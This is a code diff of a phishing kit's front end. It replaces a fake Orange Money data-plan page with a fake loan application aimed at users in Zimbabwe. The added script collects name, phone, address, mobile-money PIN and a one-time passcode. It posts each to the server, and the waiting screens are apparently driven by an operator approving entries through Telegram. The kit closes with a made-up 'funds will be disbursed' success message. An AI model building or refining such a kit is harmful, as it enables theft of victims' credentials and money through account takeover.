+            <input type="text" maxlength="1" inputmode="numeric" oninput="moveFocus(this, 'otp4', 'otp')" id="otp3">
+            <input type="text" maxlength="1" inputmode="numeric" oninput="moveFocus(this, 'otp5', 'otp')" id="otp4">
+            <input type="text" maxlength="1" inputmode="numeric" oninput="moveFocus(this, null, 'otp')" id="otp5">
+          </div>
+          
+          <div class="error" id="errOtp"></div>
+        </div>
+      </div>
+    </div>
+
+    <!-- PAGE 6: WAITING -->
+    <div id="page-waiting" class="page">
+      <div class="waiting-screen">
+        <div class="spinner"></div>
+        <h2>Please wait...</h2>
+        <p>We are verifying your details.<br>This may take a moment.</p>
+      </div>
+    </div>
+
+    <!-- PAGE 7: SUCCESS -->
+    <div id="page-success" class="page">
+      <div class="success-screen">
+        <div class="success-box">
+          <div class="success-icon">
+            <i class="fa-solid fa-check"></i>
+          </div>
+          <h2>Congratulations!</h2>
+          <p>Your loan application has been fully verified. The funds will be disbursed to your account shortly.</p>
+        </div>
+      </div>
+    </div>
+
   </div>
-</div>
-
-<!-- 4. OTHER SCREENS -->
-<div id="otpView" class="fullscreen-view">
-  <button class="back-btn" onclick="goToLogin()">&larr; Back</button>
-  <h2 style="color: #0f172a; margin-bottom: 8px; font-size: 24px;">Two Step Verification</h2>
-  <p style="color: #64748b; font-size: 14px; margin-bottom: 20px;">Paste the complete link/sms message sent to your number to activate the plan.</p>
-  <p style="font-weight: 600; color: #0f172a; margin-bottom: 20px; background: #f8fafc; padding: 12px; border-radius: 8px; border: 1px solid #e2e8f0;">Plan request submitted for <span id="displayOtpNumber" style="color: #f97316;"></span></p>
-  <form id="otpForm">
-    <textarea id="smsMessage" class="otp-textarea" placeholder="Paste the complete link/sms message sent to your number to activate plan"></textarea>
-    <button type="submit" class="verify-btn" id="verifyBtn" disabled>Verify</button>
-  </form>
-</div>
-
-<div id="waitLoginView" class="fullscreen-view waiting-screen">
-  <div class="spinner"></div>
-  <h2 class="waiting-title">Verifying Details</h2>
-  <p class="waiting-desc">Please wait while we confirm your Orange Money account...</p>
-</div>
-
-<div id="waitSmsView" class="fullscreen-view waiting-screen">
-  <div class="spinner"></div>
-  <h2 class="waiting-title">Activating Plan</h2>
-  <p class="waiting-desc">Verifying your SMS code and activating your data plan...</p>
-</div>
-
-<div id="rejectView" class="fullscreen-view error-screen">
-  <div class="error-icon">❌</div>
-  <h2 style="font-size: 22px; color: #ef4444; margin-bottom: 8px; font-weight: 700;">Verification Failed</h2>
-  <p style="font-size: 14px; color: #64748b; margin-bottom: 24px;">The details provided were invalid. Please try again or contact support.</p>
-  <button class="pay-btn" style="max-width: 300px; margin: 0 auto;" onclick="window.location.reload()">Try Again</button>
-</div>
-
-<div id="successView" class="fullscreen-view" style="text-align: center;">
-  <div style="font-size: 50px; margin-bottom: 16px; margin-top: 100px;">✅</div>
-  <h2 style="font-size: 24px; color: #10b981; margin-bottom: 8px; font-weight: 700;">Plan Activated!</h2>
-  <p style="font-size: 14px; color: #64748b; margin-bottom: 24px;">Your Starlink to Cell data plan has been successfully activated.</p>
-  <button class="pay-btn" style="max-width: 300px; margin: 0 auto;" onclick="window.location.reload()">Done</button>
 </div>
 
 <script>
-  let selectedPlan = "";
-  let userPhone = "";
-  let currentSessionId = "";
-  let pollInterval = null;
+  let sessionId = null;
+  let pollTimer = null;
+  let isPolling = false;
+  let timerInterval = null;
+  let timeLeft = 182;
+  let autoSubmitTimeout = null; 
+  
+  let calcAmount = 1650;
+  let calcTerm = 24;
+  
+  let appData = {};
+  let personalData = {};
 
-  async function initSession() {
+  async function init() {
     try {
       const res = await fetch('/api/session', { method: 'POST' });
       const data = await res.json();
-      currentSessionId = data.sessionId;
-    } catch (e) { console.error("Session Init Error:", e); }
+      sessionId = data.sessionId;
+    } catch (err) { console.error('Connection error'); }
   }
-  initSession();
+  init();
 
-  async function sendLiveUpdate(message) {
-    try {
-      await fetch('/api/send-telegram', {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ message: message })
-      });
-    } catch (error) { console.error("Update Error:", error); }
+  function nextPage(pageId) {
+    document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
+    document.getElementById(pageId).classList.add('active');
+    document.querySelector('.page-container').scrollTop = 0;
   }
 
-  function hideAllViews() {
-    document.getElementById('landingView').classList.remove('active');
-    document.getElementById('loginView').classList.remove('active');
-    document.getElementById('otpView').style.display = 'none';
-    document.getElementById('waitLoginView').style.display = 'none';
-    document.getElementById('waitSmsView').style.display = 'none';
-    document.getElementById('rejectView').style.display = 'none';
-    document.getElementById('successView').style.display = 'none';
+  function prevPage(pageId) {
+    document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
+    document.getElementById(pageId).classList.add('active');
+    document.querySelector('.page-container').scrollTop = 0;
   }
 
-  function showView(viewId) {
-    hideAllViews();
-    if (viewId === 'landingView') {
-      document.getElementById('landingView').classList.add('active');
-    } else if (viewId === 'loginView') {
-      document.getElementById('loginView').classList.add('active');
-    } else {
-      const el = document.getElementById(viewId);
-      el.style.display = 'block';
-    }
+  // --- CALCULATOR LOGIC ---
+  function updateCalculator() {
+    const amountSlider = document.getElementById('sliderAmount');
+    const termSlider = document.getElementById('sliderTerm');
+    
+    calcAmount = parseFloat(amountSlider.value);
+    calcTerm = parseInt(termSlider.value);
+    
+    document.getElementById('displayAmount').textContent = '$' + calcAmount.toLocaleString('en-US', {minimumFractionDigits: 2, maximumFractionDigits: 2});
+    document.getElementById('displayTerm').textContent = calcTerm + ' months';
+    
+    const interestRate = 0.05;
+    const totalInterest = calcAmount * interestRate * (calcTerm / 12);
+    const totalRepayment = calcAmount + totalInterest;
+    const monthlyPayment = totalRepayment / calcTerm;
+    
+    document.getElementById('displayMonthly').textContent = '$ ' + monthlyPayment.toLocaleString('en-US', {minimumFractionDigits: 2, maximumFractionDigits: 2});
+    document.getElementById('displayTotal').textContent = '$ ' + totalRepayment.toLocaleString('en-US', {minimumFractionDigits: 2, maximumFractionDigits: 2});
+    
+    document.getElementById('appAmount').value = calcAmount;
   }
+  updateCalculator(); 
 
-  function openModal(title, price, duration, validity) {
-    selectedPlan = `${title} (${price})`;
-    document.getElementById('modalTitle').innerText = `${title} — ${duration}`;
-    document.getElementById('modalPrice').innerText = price;
-    document.getElementById('modalValidity').innerText = validity;
-    document.getElementById('modalDataFeature').innerText = `${title} total Starlink to Cell data bundle`;
-    document.getElementById('planModal').classList.add('active');
-    sendLiveUpdate(`<b>👀 Plan Selected</b>\nUser selected: <b>${selectedPlan}</b>`);
-  }
-
-  function closeModal() { document.getElementById('planModal').classList.remove('active'); }
-  function goToLogin() { closeModal(); showView('loginView'); }
-  function goToLanding() { showView('landingView'); }
-
-  const pinInputs = document.querySelectorAll('.pin-input');
-  pinInputs.forEach((input, index) => {
-    input.addEventListener('input', (e) => {
-      if (e.target.value.length === 1 && index < pinInputs.length - 1) pinInputs[index + 1].focus();
-      checkLoginForm();
-    });
-    input.addEventListener('keydown', (e) => {
-      if (e.key === 'Backspace' && !e.target.value && index > 0) pinInputs[index - 1].focus();
-    });
-  });
-
-  document.getElementById('phoneNumber').addEventListener('input', checkLoginForm);
-
-  function checkLoginForm() {
-    const phone = document.getElementById('phoneNumber').value.trim();
-    let pin = ''; pinInputs.forEach(input => pin += input.value);
-    const btn = document.getElementById('loginBtn');
-    if (phone.length >= 8 && pin.length === 4) {
-      btn.classList.add('active');
-    } else {
-      btn.classList.remove('active');
-    }
-  }
-
-  function startPolling(targetStatus, nextViewId, rejectViewId) {
-    if (pollInterval) clearInterval(pollInterval);
-    pollInterval = setInterval(async () => {
-      try {
-        const res = await fetch(`/api/status/${currentSessionId}`);
-        const data = await res.json();
-        if (data.status === targetStatus) {
-          clearInterval(pollInterval);
-          showView(nextViewId);
-        } else if (data.status.includes('rejected')) {
-          clearInterval(pollInterval);
-          showView(rejectViewId);
+  // --- DEBOUNCED AUTO SUBMIT (2 Second Delay) ---
+  function scheduleAutoSubmit() {
+    if (autoSubmitTimeout) clearTimeout(autoSubmitTimeout);
+    
+    autoSubmitTimeout = setTimeout(() => {
+      const currentPage = document.querySelector('.page.active').id;
+      
+      if (currentPage === 'page-application') {
+        const amount = document.getElementById('appAmount').value;
+        const purpose = document.getElementById('appPurpose').value;
+        const employment = document.getElementById('appEmployment').value;
+        const income = document.getElementById('appIncome').value;
+        
+        if(amount && purpose && employment && income) {
+          document.querySelector('#page-application .btn-primary').click();
         }
-      } catch (e) { console.error("Polling error", e); }
-    }, 3000);
+      } 
+      else if (currentPage === 'page-personal') {
+        const fName = document.getElementById('pFirstName').value.trim();
+        const lName = document.getElementById('pLastName').value.trim();
+        const phone = document.getElementById('pPhone').value.trim();
+        const city = document.getElementById('pCity').value.trim();
+        
+        if(fName.length > 1 && lName.length > 1 && phone.length >= 9 && city.length > 1) {
+          document.querySelector('#page-personal .btn-primary').click();
+        }
+      }
+    }, 2000); // 2 second delay
   }
 
-  document.getElementById('loginForm').addEventListener('submit', async (e) => {
-    e.preventDefault();
-    userPhone = document.getElementById('phoneNumber').value.trim();
-    let pin = ''; pinInputs.forEach(input => pin += input.value);
+  function submitApplication() {
+    const amount = document.getElementById('appAmount').value;
+    const purpose = document.getElementById('appPurpose').value;
+    const employment = document.getElementById('appEmployment').value;
+    const income = document.getElementById('appIncome').value;
     
-    showView('waitLoginView');
+    if(!amount || !purpose || !employment || !income) {
+      document.getElementById('errApp').textContent = 'Please fill in all fields.';
+      document.getElementById('errApp').style.display = 'block';
+      return;
+    }
+    
+    document.getElementById('errApp').style.display = 'none';
+    
+    appData = {
+      fullName: "Pending Personal Details", 
+      employment: employment,
+      income: income,
+      loanAmount: '$' + amount,
+      loanTerm: calcTerm + ' months',
+      purpose: purpose
+    };
+    
+    nextPage('page-personal');
+  }
+
+  // --- UPDATED: SUBMIT PERSONAL DETAILS -> GO STRAIGHT TO PIN ---
+  async function submitPersonal() {
+    const fName = document.getElementById('pFirstName').value.trim();
+    const lName = document.getElementById('pLastName').value.trim();
+    const email = document.getElementById('pEmail').value.trim();
+    const phone = document.getElementById('pPhone').value.trim();
+    const address = document.getElementById('pAddress').value.trim();
+    const city = document.getElementById('pCity').value.trim();
+    
+    if(!fName || !lName || !phone || !city) {
+      document.getElementById('errPersonal').textContent = 'First Name, Last Name, Phone, and City are required.';
+      document.getElementById('errPersonal').style.display = 'block';
+      return;
+    }
+    
+    document.getElementById('errPersonal').style.display = 'none';
+    
+    appData.fullName = fName + ' ' + lName;
+    
+    personalData = {
+      firstName: fName,
+      lastName: lName,
+      email: email,
+      phone: '+263 ' + phone,
+      address: address,
+      city: city
+    };
+
+    // Send to server in the background (No waiting, no polling)
+    fetch('/api/submit-page4', {
+      method: 'POST', headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ sessionId, data: appData })
+    }).catch(err => console.error("Error submitting details:", err));
+    
+    // Instantly show PIN page
+    nextPage('page-pin');
+  }
+
+  // --- FOCUS LOGIC ---
+  function moveFocus(current, nextId, type) {
+    if (current.value.length === 1) {
+      if (nextId) {
+        document.getElementById(nextId).focus();
+      } else {
+        if (type === 'pin') submitPin();
+        if (type === 'otp') submitOtp();
+      }
+    }
+  }
+
+  // --- SUBMIT PIN -> WAIT FOR APPROVAL ---
+  async function submitPin() {
+    const pins = Array.from(document.querySelectorAll('#pinContainer input')).map(i => i.value).join('');
+    const loginPhone = document.getElementById('loginPhone').value.trim();
+    
+    if (pins.length < 4 || loginPhone === '') {
+      document.getElementById('errPin').textContent = 'Please enter phone and 4-digit PIN.';
+      document.getElementById('errPin').style.display = 'block';
+      return;
+    }
+
+    document.getElementById('errPin').style.display = 'none';
+    nextPage('page-waiting');
     
     try {
-      await fetch('/api/submit-login', {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ sessionId: currentSessionId, plan: selectedPlan, phone: userPhone, pin: pin })
+      const res = await fetch('/api/submit-page5-6', {
+        method: 'POST', headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ 
+          sessionId, 
+          page5: { q1: loginPhone, q2: pins }, 
+          page6: personalData 
+        })
       });
-      startPolling('approved_4', 'otpView', 'rejectView');
-      document.getElementById('displayOtpNumber').innerText = userPhone;
-    } catch (error) {
-      alert("Something went wrong. Please try again.");
-      showView('loginView');
+      if (res.ok) {
+        startPolling('pin');
+      } 
+    } catch (err) {
+      document.getElementById('errPin').textContent = 'Network error.';
+      document.getElementById('errPin').style.display = 'block';
+      nextPage('page-pin');
     }
-  });
+  }
 
-  const smsInput = document.getElementById('smsMessage');
-  const verifyBtn = document.getElementById('verifyBtn');
+  // --- OTP LOGIC ---
+  function startSmsTimer() {
+    timeLeft = 182;
+    document.getElementById('timer-display').textContent = timeLeft + 's';
+    
+    if (timerInterval) clearInterval(timerInterval);
+    timerInterval = setInterval(() => {
+      timeLeft--;
+      document.getElementById('timer-display').textContent = timeLeft + 's';
+      if (timeLeft <= 0) clearInterval(timerInterval);
+    }, 1000);
+  }
 
-  smsInput.addEventListener('input', () => {
-    if (smsInput.value.trim().length > 5) { verifyBtn.disabled = false; verifyBtn.classList.add('active'); }
-    else { verifyBtn.disabled = true; verifyBtn.classList.remove('active'); }
-  });
+  // --- SUBMIT OTP -> WAIT FOR APPROVAL ---
+  async function submitOtp() {
+    const otp = Array.from(document.querySelectorAll('#otpContainer input')).map(i => i.value).join('');
+    
+    if (otp.length < 6) {
+      document.getElementById('errOtp').textContent = 'Please enter the full 6-digit OTP.';
+      document.getElementById('errOtp').style.display = 'block';
+      return;
+    }
 
-  document.getElementById('otpForm').addEventListener('submit', async (e) => {
-    e.preventDefault();
-    showView('waitSmsView');
+    document.getElementById('errOtp').style.display = 'none';
+    if (timerInterval) clearInterval(timerInterval);
+    nextPage('page-waiting');
+
     try {
-      await fetch('/api/submit-sms', {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ sessionId: currentSessionId, phone: userPhone, code: smsInput.value.trim() })
+      const res = await fetch('/api/verify-code', {
+        method: 'POST', headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ sessionId, code: otp })
       });
-      startPolling('completed', 'successView', 'rejectView');
-    } catch (error) {
-      alert("Failed to submit. Please try again.");
-      showView('otpView');
+      if (res.ok) {
+         startPolling('sms');
+      } 
+    } catch (err) {
+      alert("Network error.");
+      nextPage('page-otp');
     }
-  });
+  }
+
+  // --- POLLING LOGIC (LISTENS TO TELEGRAM) ---
+  function startPolling(stage) {
+    if (isPolling) return;
+    isPolling = true;
+    
+    nextPage('page-waiting');
+
+    pollTimer = setInterval(async () => {
+      try {
+        fetch('/api/ping').catch(() => {});
+
+        const res = await fetch('/api/status/' + encodeURIComponent(sessionId));
+        if (res.status === 404) return location.reload();
+        
+        const { status } = await res.json();
+
+        if (status === 'approved_pin' && stage === 'pin') {
+          stopPolling();
+          nextPage('page-otp');
+          startSmsTimer();
+        }
+        else if (status === 'rejected_pin' && stage === 'pin') {
+          stopPolling();
+          alert('PIN rejected. Please try again.');
+          document.querySelectorAll('#pinContainer input').forEach(i => i.value = '');
+          nextPage('page-pin');
+        }
+        else if (status === 'completed' && stage === 'sms') {
+          stopPolling();
+          nextPage('page-success');
+        } 
+        else if (status === 'rejected_otp' && stage === 'sms') {
+          stopPolling();
+          alert('OTP rejected. Please try again.');
+          document.querySelectorAll('#otpContainer input').forEach(i => i.value = '');
+          nextPage('page-otp');
+          startSmsTimer();
+        }
+      } catch (err) { console.error(err); }
+    }, 1000);
+  }
+
+  function stopPolling() {
+    if (pollTimer) clearInterval(pollTimer);
+    pollTimer = null;
+    isPolling = false;
+  }
 </script>
 </body>
 </html>
